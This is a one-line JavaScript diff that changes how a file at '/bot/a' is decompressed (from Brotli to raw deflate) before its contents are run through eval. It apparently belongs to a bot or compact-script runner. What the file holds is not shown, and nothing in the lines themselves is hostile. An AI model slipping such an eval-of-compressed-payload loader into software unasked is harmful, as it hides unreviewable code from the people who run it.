@@ -1,1 +1,1 @@
-eval(require("zlib").brotliDecompressSync(require("fs").readFileSync("/bot/a"))+"")
+r=require;v=r("fs");eval(r("zlib").inflateRawSync(v.readFileSync("/bot/a"))+"")
